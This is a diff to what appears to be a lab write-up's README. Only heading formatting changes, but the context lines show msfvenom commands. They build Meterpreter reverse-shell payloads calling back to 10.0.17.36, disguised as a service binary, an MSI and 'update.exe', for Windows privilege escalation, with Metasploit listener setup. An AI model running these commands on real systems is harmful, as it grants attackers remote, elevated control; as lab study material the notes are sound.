@@ -462,12 +462,12 @@ https://github.com/user-attachments/assets/03648594-2e67-4f89-8591-a32218964334
 
 
 
-##Vulnerabilities exploited for this task:
+## Vulnerabilities exploited for this task:
 
 Before running make sure msf is updated 
 msfconsole -q
 
-###Unquoted Service path
+### Unquoted Service path
 
  Msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.17.36 LPORT=8000 -f exe-service > Vulnerable.exe
 
@@ -478,7 +478,7 @@ msf6 exploit(multi/handler) > set LPORT 8000
 msf6 exploit(multi/handler) > show options
 msf6 exploit(multi/handler) > exploit -j
 
-###Always install Elevated
+### Always install Elevated
 Msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.17.36 LPORT=8001 -f msi > payload.msi
 
 msf6 > use exploit/multi/handler
@@ -489,7 +489,7 @@ msf6 exploit(multi/handler) > show options
 msf6 exploit(multi/handler) > exploit -j
 
 
-###Startup Folder
+### Startup Folder
 Msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.17.36 LPORT=8002 -f exe > update.exe
 
 msf6 > use exploit/multi/handler
